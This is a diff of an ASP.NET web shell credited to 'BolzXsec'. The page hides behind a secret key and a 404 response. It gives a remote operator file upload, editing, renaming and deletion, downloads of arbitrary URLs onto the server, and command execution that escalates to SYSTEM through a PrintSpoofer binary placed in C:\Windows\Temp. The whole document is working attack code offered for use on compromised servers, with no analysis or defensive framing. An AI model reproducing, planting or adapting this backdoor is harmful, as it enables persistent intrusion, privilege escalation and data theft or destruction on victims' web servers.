@@ -4,266 +4,246 @@
 <%@ Import Namespace="System.Diagnostics" %>
 <%@ Import Namespace="System.Collections.Generic" %>
 <%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Net" %>
 <%@ Import Namespace="System.Web" %>
 
 <script runat="server">
-    // 1. Configuration
-    string url_key = "LojinBang"; 
+    string key = "KEY_LORD"; // Ganti dengan key rahasia LORD
     string cwd = "";
     string msg = "";
     string output = "";
-    string editFile = "";
-    string content = "";
-    List<string> files = new List<string>();
 
     void Page_Load(object sender, EventArgs e) {
-        // Cek URL Key
-        string req_key = Request["k"];
-        if (req_key != url_key) {
-            Response.StatusCode = 404;
-            Response.End();
-            return;
-        }
+        if (Request["k"] != key) { Response.StatusCode = 404; Response.End(); return; }
 
         // Set CWD
-        cwd = Request["d"] ?? Request["cwd"] ?? Server.MapPath(".");
-        cwd = cwd.Replace("/", "\\");
-        if (cwd.EndsWith("\\") && cwd.Length > 3) cwd = cwd.Substring(0, cwd.Length - 1);
+        string reqPath = Request["path"];
+        cwd = string.IsNullOrEmpty(reqPath) ? Server.MapPath(".") : reqPath;
         
-        try { if (!Directory.Exists(cwd)) cwd = Server.MapPath("."); } catch { cwd = Server.MapPath("."); }
+        try {
+            cwd = Path.GetFullPath(cwd);
+            if (!Directory.Exists(cwd)) cwd = Server.MapPath(".");
+        } catch { cwd = Server.MapPath("."); }
 
-        // Action: Upload File
+        // Action: Upload File Biasa
         if (Request.Files.Count > 0 && Request.Files[0].FileName != "") {
             try {
                 string target = Path.Combine(cwd, Path.GetFileName(Request.Files[0].FileName));
                 Request.Files[0].SaveAs(target);
-                msg = "Uploaded: " + Path.GetFileName(target);
-            } catch (Exception ex) { msg = "Upload failed: " + ex.Message; }
+                msg = "<font color='green'>File Uploaded: " + target + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Upload Failed: " + ex.Message + "</font>"; }
+        }
+
+        // Action: Upload dari URL (Wget)
+        string darilink = Request["darilink"];
+        if (!string.IsNullOrEmpty(darilink) && !string.IsNullOrEmpty(Request["namalink"])) {
+            try {
+                string target = Path.Combine(cwd, Request["namalink"]);
+                using (WebClient wc = new WebClient()) {
+                    wc.Headers.Add("User-Agent", "Mozilla/5.0");
+                    wc.DownloadFile(darilink, target);
+                }
+                msg = "<font color='green'>Wget Success: " + target + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Wget Failed: " + ex.Message + "</font>"; }
         }
 
         // Action: Create File
-        string create_file = Request["create_file"];
-        if (!string.IsNullOrEmpty(create_file)) {
+        if (!string.IsNullOrEmpty(Request["createfile"])) {
             try {
-                File.WriteAllText(Path.Combine(cwd, create_file), "");
-                msg = "File created: " + create_file;
-            } catch (Exception ex) { msg = "Create failed: " + ex.Message; }
+                string target = Path.Combine(cwd, Request["createfile"]);
+                File.WriteAllText(target, "");
+                msg = "<font color='green'>File Created: " + target + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Create Failed: " + ex.Message + "</font>"; }
         }
 
-        // Action: Create Dir
-        string create_dir = Request["create_dir"];
-        if (!string.IsNullOrEmpty(create_dir)) {
+        // Action: Create Folder
+        if (!string.IsNullOrEmpty(Request["createfolder"])) {
             try {
-                Directory.CreateDirectory(Path.Combine(cwd, create_dir));
-                msg = "Dir created: " + create_dir;
-            } catch (Exception ex) { msg = "Mkdir failed: " + ex.Message; }
-        }
-
-        // Action: Rename
-        string r_old = Request["rename_old"];
-        string r_new = Request["rename_new"];
-        if (!string.IsNullOrEmpty(r_old) && !string.IsNullOrEmpty(r_new)) {
-            try {
-                string old_path = Path.Combine(cwd, r_old);
-                string new_path = Path.Combine(cwd, r_new);
-                if (Directory.Exists(old_path)) Directory.Move(old_path, new_path);
-                else File.Move(old_path, new_path);
-                msg = "Renamed: " + r_old + " -> " + r_new;
-            } catch (Exception ex) { msg = "Rename failed: " + ex.Message; }
+                string target = Path.Combine(cwd, Request["createfolder"]);
+                Directory.CreateDirectory(target);
+                msg = "<font color='green'>Folder Created: " + target + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Create Failed: " + ex.Message + "</font>"; }
         }
 
         // Action: Delete
-        string delFile = Request["del"];
-        if (!string.IsNullOrEmpty(delFile)) {
+        string del = Request["del"];
+        if (!string.IsNullOrEmpty(del)) {
             try {
-                string delPath = Path.Combine(cwd, delFile);
-                if (File.Exists(delPath)) File.Delete(delPath);
-                else if (Directory.Exists(delPath)) Directory.Delete(delPath, true);
-                msg = "Deleted: " + delFile;
-            } catch (Exception ex) { msg = "Delete failed: " + ex.Message; }
+                string target = Path.Combine(cwd, del);
+                if (Directory.Exists(target)) Directory.Delete(target, true);
+                else if (File.Exists(target)) File.Delete(target);
+                msg = "<font color='green'>Deleted: " + del + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Delete Failed: " + ex.Message + "</font>"; }
         }
 
-        // Action: Edit (Load)
-        string edit = Request["edit"];
-        if (!string.IsNullOrEmpty(edit)) {
+        // Action: Rename
+        string oldName = Request["rename_old"];
+        string newName = Request["rename_new"];
+        if (!string.IsNullOrEmpty(oldName) && !string.IsNullOrEmpty(newName)) {
             try {
-                editFile = Path.Combine(cwd, edit);
-                if (File.Exists(editFile)) content = File.ReadAllText(editFile);
-            } catch { }
+                string target = Path.Combine(cwd, oldName);
+                string newTarget = Path.Combine(cwd, newName);
+                if (Directory.Exists(target)) Directory.Move(target, newTarget);
+                else if (File.Exists(target)) File.Move(target, newTarget);
+                msg = "<font color='green'>Renamed to: " + newName + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Rename Failed: " + ex.Message + "</font>"; }
         }
 
-        // Action: Edit (Save)
+        // Action: Edit File
         if (!string.IsNullOrEmpty(Request["save_edit"]) && !string.IsNullOrEmpty(Request["edit_path"])) {
             try {
                 File.WriteAllText(Request["edit_path"], Request["content"]);
-                msg = "Saved: " + Path.GetFileName(Request["edit_path"]);
-                cwd = Path.GetDirectoryName(Request["edit_path"]);
-            } catch (Exception ex) { msg = "Save failed: " + ex.Message; }
+                msg = "<font color='green'>Saved: " + Request["edit_path"] + "</font>";
+            } catch (Exception ex) { msg = "<font color='red'>Save Failed: " + ex.Message + "</font>"; }
         }
 
-        // Action: Command Execution (SYSTEM via PrintSpoofer)
-        string cmd = Request["cmd"];
-        if (!string.IsNullOrEmpty(cmd)) {
-            output = RunSystemCmd(cmd);
+        // Action: Command Execution (AS SYSTEM via ps.exe)
+        if (!string.IsNullOrEmpty(Request["cmd"])) {
+            string tempOut = Path.GetTempFileName();
+            try {
+                string psExe = @"C:\Windows\Temp\ps.exe";
+                string cmdline = File.Exists(psExe) 
+                    ? string.Format("\"{0}\" -c \"cmd /c {1} > {2}\"", psExe, Request["cmd"], tempOut)
+                    : string.Format("/c {0} > {1}", Request["cmd"], tempOut);
+                
+                ProcessStartInfo psi = new ProcessStartInfo("cmd.exe", cmdline);
+                psi.UseShellExecute = false;
+                psi.CreateNoWindow = true;
+                Process p = Process.Start(psi);
+                p.WaitForExit();
+                
+                output = File.Exists(tempOut) ? File.ReadAllText(tempOut) : "[-] No output.";
+                File.Delete(tempOut);
+            } catch (Exception ex) { output = "[-] Cmd Failed: " + ex.Message; }
         }
-
-        // File List
-        try {
-            string[] dirs = Directory.GetFileSystemEntries(cwd);
-            foreach (string d in dirs) files.Add(Path.GetFileName(d));
-        } catch { }
     }
 
-    // Fungsi eksekusi command sebagai SYSTEM (menggunakan ps.exe)
-    string RunSystemCmd(string cmd) {
-        try {
-            string tempOut = Path.GetTempFileName();
-            // PrintSpoofer path
-            string psExe = @"C:\Windows\Temp\ps.exe"; 
-            string fullCmd = "";
-
-            if (File.Exists(psExe)) {
-                // Jika PrintSpoofer ada, jalan sebagai SYSTEM
-                fullCmd = string.Format("\"{0}\" -c \"cmd /c {1} > {2}\"", psExe, cmd, tempOut);
-            } else {
-                // Fallback jika PrintSpoofer tidak ada
-                fullCmd = string.Format("/c {0} > {1}", cmd, tempOut);
-            }
-
-            ProcessStartInfo psi = new ProcessStartInfo("cmd.exe", fullCmd);
-            psi.UseShellExecute = false;
-            psi.CreateNoWindow = true;
-            Process p = Process.Start(psi);
-            p.WaitForExit();
-
-            string result = File.Exists(tempOut) ? File.ReadAllText(tempOut) : "[-] Failed to run.";
-            File.Delete(tempOut);
-            return result;
-        } catch (Exception ex) { return "[-] Error: " + ex.Message; }
+    string GetBreadcrumb(string path) {
+        string[] parts = path.Replace("/", "\\").Split('\\');
+        string current = "";
+        List<string> links = new List<string>();
+        foreach (string p in parts) {
+            if (string.IsNullOrEmpty(p)) continue;
+            current += p + "\\";
+            links.Add("<a href='?k=" + key + "&path=" + Server.UrlEncode(current) + "'>" + p + "</a>");
+        }
+        return string.Join(" \\ ", links.ToArray());
     }
 </script>
 
 <!DOCTYPE html>
-<html lang="en">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <title>.</title>
+    <title>Oops, something lost</title>
+    <link rel="icon" href="https://raw.githubusercontent.com/Bolz1337/tool/refs/heads/main/load.png" type="image/png">
     <style>
-        body { background: #0d1117; color: #c9d1d9; font-family: monospace; padding: 20px; }
-        pre { background: #161b22; padding: 10px; border-radius: 5px; overflow-x: auto; color: #7ee787; }
-        input, button, textarea { background: #21262d; color: #fff; border: 1px solid #30363d; padding: 5px; font-family: monospace; }
-        a { color: #58a6ff; text-decoration: none; }
-        a:hover { text-decoration: underline; }
-        .box { border: 1px solid #30363d; padding: 15px; margin-bottom: 15px; border-radius: 5px; }
-        table { width: 100%; border-collapse: collapse; text-align: left; }
-        th, td { padding: 8px; border-bottom: 1px solid #30363d; }
-        .msg { color: #f0883e; margin-bottom: 10px; }
-        .footer { text-align: center; margin-top: 30px; color: #8b949e; font-size: 12px; border-top: 1px solid #30363d; padding-top: 10px; }
+        body { background: #1f1f1f; color: #ffffff; font-family: "Dosis", sans-serif; padding: 20px; text-shadow: 0px 0px 1px #757575; }
+        table { border: 1px #000000 dotted; table-layout: fixed; width: 100%; max-width: 900px; margin: auto; }
+        td { word-wrap: break-word; padding: 5px; }
+        a { color: #ffffff; text-decoration: none; }
+        a:hover { color: #000000; text-shadow: 0px 0px 10px #ffffff; }
+        input, select, textarea { border: 1px #000000 solid; border-radius: 5px; background: transparent; color: #fff; padding: 3px; font-family: inherit; }
+        .up { cursor: pointer; }
+        .first { background-color: #25383C; }
+        pre { background: #161b22; padding: 10px; border-radius: 5px; color: #7ee787; overflow-x: auto; }
     </style>
 </head>
 <body>
-    <h3># <%= Server.HtmlEncode(cwd) %></h3>
-    <% if (!string.IsNullOrEmpty(msg)) { %><div class="msg"><%= Server.HtmlEncode(msg) %></div><% } %>
+<center><h2>BolzXsec</h2></center>
+<table border="0" cellpadding="3" cellspacing="1" align="center">
+<tr><td>
+    <b>Server:</b> <%= Server.HtmlEncode(Request.ServerVariables["SERVER_SOFTWARE"]) %><br>
+    <b>System:</b> <%= Server.HtmlEncode(Environment.OSVersion.ToString()) %><br>
+    <b>User:</b> <%= Server.HtmlEncode(WindowsIdentity.GetCurrent().Name) %><br>
+    <b>Directory:</b> <%= GetBreadcrumb(cwd) %>
+    <br><br>
+    <% if (!string.IsNullOrEmpty(msg)) { %><%= msg %><br><br><% } %>
+</td></tr></table><br>
 
-    <!-- Form CD + Navigasi -->
-    <div class="box">
-        <form method="POST">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="text" name="cwd" value="<%= Server.HtmlEncode(cwd) %>" style="width: 60%;" autocomplete="off">
-            <button type="submit">Go</button>
-        </form>
-        <div style="margin-top: 5px;">
-            <a href="?k=<%= url_key %>&d=<%= Server.UrlEncode(Path.GetDirectoryName(cwd)) %>">[ .. ]</a>
-            &nbsp;|&nbsp;
-            <a href="?k=<%= url_key %>&d=<%= Server.UrlEncode(Server.MapPath(".")) %>">[ Home ]</a>
-        </div>
-    </div>
+<table width="700" border="0" cellpadding="3" cellspacing="1" align="center">
+<tr><td>
+    <b>Upload File:</b><br>
+    <form enctype="multipart/form-data" method="post">
+        <input type="radio" name="dirnya" value="1" checked> current_dir
+        <input type="radio" name="dirnya" value="2"> document_root
+        <br><input type="file" name="f"> 
+        <input type="submit" value="Upload" class="up">
+        <br>
+        <input type="text" name="darilink" placeholder="https://site.xyz/upload.txt" style="width: 300px;">
+        <input type="text" name="namalink" size="10" placeholder="file.txt">
+        <input type="submit" value="Wget" class="up">
+    </form>
 
-    <!-- Upload + Create + Rename -->
-    <div class="box">
-        <form method="POST" enctype="multipart/form-data" style="display:inline-block; margin-right: 20px;">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="file" name="f">
-            <button type="submit">Upload</button>
-        </form>
-        <form method="POST" style="display:inline-block; margin-right: 20px;">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="text" name="create_file" placeholder="file.aspx" style="width: 120px;">
-            <button type="submit">Create File</button>
-        </form>
-        <form method="POST" style="display:inline-block; margin-right: 20px;">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="text" name="create_dir" placeholder="folder" style="width: 120px;">
-            <button type="submit">Create Dir</button>
-        </form>
-        <br><br>
-        <form method="POST" style="display:inline-block; margin-right: 20px;">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="text" name="rename_old" placeholder="file_lama" style="width: 120px;">
-            <input type="text" name="rename_new" placeholder="file_baru" style="width: 120px;">
-            <button type="submit">Rename</button>
-        </form>
-    </div>
+    <b>Create File:</b>
+    <form method="post"><input type="text" name="createfile" placeholder="newfile.txt" required> <input type="submit" value="Create" class="up"></form>
 
-    <!-- CMD -->
-    <div class="box">
-        <form method="POST">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="text" name="cmd" placeholder="command" style="width: 70%;" autocomplete="off" autofocus>
-            <button type="submit">Run</button>
-        </form>
-        <% if (!string.IsNullOrEmpty(output)) { %>
-            <pre><%= Server.HtmlEncode(output) %></pre>
-        <% } %>
-    </div>
+    <b>Create Folder:</b>
+    <form method="post"><input type="text" name="createfolder" placeholder="newfolder" required> <input type="submit" value="Create" class="up"></form>
 
-    <!-- File Manager -->
-    <div class="box">
-        <h4>File Manager</h4>
-        <table>
-            <tr><th>Name</th><th>Size</th><th>Action</th></tr>
-            <% foreach (string file in files) { 
-                string path = Path.Combine(cwd, file);
-                bool isDir = Directory.Exists(path);
-                long size = 0;
-                try { size = isDir ? 0 : new FileInfo(path).Length; } catch {}
+    <b>Command (AS SYSTEM):</b>
+    <form method="post">
+        <input type="text" name="cmd" placeholder="whoami /all" style="width: 70%;">
+        <input type="submit" value="Run" class="up">
+    </form>
+    <% if (!string.IsNullOrEmpty(output)) { %><pre><%= Server.HtmlEncode(output) %></pre><% } %>
+</td></tr>
+</table><br>
+
+<%
+    // List Files
+    try {
+        string[] dirs = Directory.GetDirectories(cwd);
+        string[] files = Directory.GetFiles(cwd);
+        
+        Response.Write("<div id='content'><table width='700' border='0' cellpadding='3' cellspacing='1' align='center'>");
+        Response.Write("<tr class='first'><td><center>Name</center></td><td><center>Size</center></td><td><center>Options</center></td></tr>");
+
+        // Tampilkan Directories
+        foreach (string d in dirs) {
+            string name = Path.GetFileName(d);
+            Response.Write("<tr><td><a href='?k=" + key + "&path=" + Server.UrlEncode(d) + "'>" + Server.HtmlEncode(name) + "/</a></td><td><center>--</center></td><td><center>");
+            Response.Write("<a href='?k=" + key + "&path=" + Server.UrlEncode(cwd) + "&del=" + Server.UrlEncode(name) + "' onclick=\"return confirm('Delete folder?')\">del</a></center></td></tr>");
+        }
+
+        // Tampilkan Files
+        foreach (string f in files) {
+            string name = Path.GetFileName(f);
+            long size = new FileInfo(f).Length / 1024;
+            string sizeStr = size >= 1024 ? (size/1024) + " MB" : size + " KB";
+            Response.Write("<tr><td><a href='?k=" + key + "&path=" + Server.UrlEncode(cwd) + "&edit=" + Server.UrlEncode(name) + "'>" + Server.HtmlEncode(name) + "</a></td><td><center>" + sizeStr + "</center></td><td><center>");
+            Response.Write("<a href='?k=" + key + "&path=" + Server.UrlEncode(cwd) + "&edit=" + Server.UrlEncode(name) + "'>edit</a> | ");
+            Response.Write("<a href='?k=" + key + "&path=" + Server.UrlEncode(cwd) + "&del=" + Server.UrlEncode(name) + "' onclick=\"return confirm('Delete file?')\">del</a></center></td></tr>");
+        }
+        
+        Response.Write("</table></div>");
+    } catch (Exception ex) {
+        Response.Write("<center><font color='red'>Cannot read directory: " + ex.Message + "</font></center>");
+    }
+%>
+
+<%
+    // Edit Modal
+    string edit = Request["edit"];
+    if (!string.IsNullOrEmpty(edit)) {
+        string editPath = Path.Combine(cwd, edit);
+        try {
+            string content = File.ReadAllText(editPath);
             %>
-                <tr>
-                    <td>
-                        <% if (isDir) { %>
-                            [DIR] <a href="?k=<%= url_key %>&d=<%= Server.UrlEncode(path) %>"><%= Server.HtmlEncode(file) %></a>
-                        <% } else { %>
-                            [FILE] <%= Server.HtmlEncode(file) %>
-                        <% } %>
-                    </td>
-                    <td><%= isDir ? "-" : size + " b" %></td>
-                    <td>
-                        <% if (!isDir) { %>
-                            <a href="?k=<%= url_key %>&d=<%= Server.UrlEncode(cwd) %>&edit=<%= Server.UrlEncode(file) %>">edit</a> |
-                            <a href="?k=<%= url_key %>&d=<%= Server.UrlEncode(cwd) %>&del=<%= Server.UrlEncode(file) %>" onclick="return confirm('Delete?')">del</a>
-                        <% } %>
-                    </td>
-                </tr>
-            <% } %>
-        </table>
-    </div>
+            <br><table width="700" border="0" cellpadding="3" cellspacing="1" align="center">
+            <tr class="first"><td>Edit File: <%= Server.HtmlEncode(edit) %></td></tr>
+            <tr><td>
+                <form method="post">
+                    <textarea name="content" rows="15" style="width: 100%;"><%= Server.HtmlEncode(content) %></textarea><br>
+                    <input type="hidden" name="edit_path" value="<%= Server.HtmlEncode(editPath) %>">
+                    <input type="submit" name="save_edit" value="Save" class="up">
+                </form>
+            </td></tr>
+            </table>
+            <%
+        } catch (Exception ex) { Response.Write("<center><font color='red'>Cannot edit file: " + ex.Message + "</font></center>"); }
+    }
+%>
 
-    <!-- Edit File Modal -->
-    <% if (!string.IsNullOrEmpty(editFile)) { %>
-    <div class="box">
-        <h4>Editing: <%= Server.HtmlEncode(Path.GetFileName(editFile)) %></h4>
-        <form method="POST">
-            <input type="hidden" name="k" value="<%= url_key %>">
-            <input type="hidden" name="edit_path" value="<%= Server.HtmlEncode(editFile) %>">
-            <textarea name="content" rows="15" style="width: 100%;"><%= Server.HtmlEncode(content) %></textarea>
-            <button type="submit" name="save_edit" value="1">Save</button>
-            <a href="?k=<%= url_key %>&d=<%= Server.UrlEncode(cwd) %>" style="display:inline-block; margin-top: 5px;">Cancel</a>
-        </form>
-    </div>
-    <% } %>
-
-    <div class="footer">
-        Coded by BolzX
-    </div>
+<center><br>&copy; 2025 BolzXsec</center>
 </body>
 </html>
